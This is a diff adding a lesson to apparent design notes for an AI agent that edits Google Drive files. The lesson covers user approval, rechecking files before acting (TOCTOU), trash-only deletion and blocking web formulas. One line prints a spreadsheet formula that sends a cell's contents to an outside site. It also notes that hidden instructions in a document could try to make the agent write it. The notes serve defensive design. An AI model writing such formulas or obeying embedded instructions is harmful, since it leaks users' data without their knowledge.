@@ -912,3 +912,25 @@ The audit log was empty.
   pass the complete text in the goal.
 - **Bug from the first real use:** page 2 of a file list failed. Google wants exactly the same query
   for every page, but ours contained the current second. Now it uses whole days.
+
+## Lesson 15: Changing what already exists (`plugins/drive/changes.py`, `backup.py`)
+
+- **Creating is easy to undo, changing isn't.** So each change is: plan -> ask -> check again -> do.
+- **The card must tell the truth.** The model says "delete file X", but how do you know X is that
+  file? The name on the card comes from Google's own search result (`Seen`), not from the model. A
+  file no search has shown can't be changed at all.
+- **What you approve is what runs.** The plan is stored with your yes. Minutes can pass before you
+  click, so the file is looked up again: renamed or moved in between -> nothing happens. (This gap
+  between checking and doing is a classic bug, called TOCTOU: time of check, time of use.)
+- **"Delete" means trash.** gwscli has no permanent delete, and Google keeps trash for 30 days.
+  Folders can't be changed at all: one folder can hold hundreds of files.
+- **Google asks too.** `trash_file` waits for "ALLOW_ONCE". Your Approve is that answer: one place in
+  the code sends it, only for the file you approved.
+- **Replace needs exactly one match.** "Change 900 to 950" could hit five places. More than one ->
+  refused, unless you asked for all. If someone edits the document at that moment, Google refuses.
+- **A formula can leak data.** `=IMPORTDATA("http://site/?"&A1)` sends cell A1 to a website, with no
+  click. A document with hidden instructions could try that, so web formulas are blocked.
+- **Backups don't pass through the model.** The agent names a path; code zips and uploads it.
+- **Documentation said no, the test said yes.** Google's docs say our sign-in can only change files
+  Argus created, yet renaming another Google Doc worked. The same test had a side effect I hadn't
+  expected (the "last modified" date changed), so later tests used files made for testing.
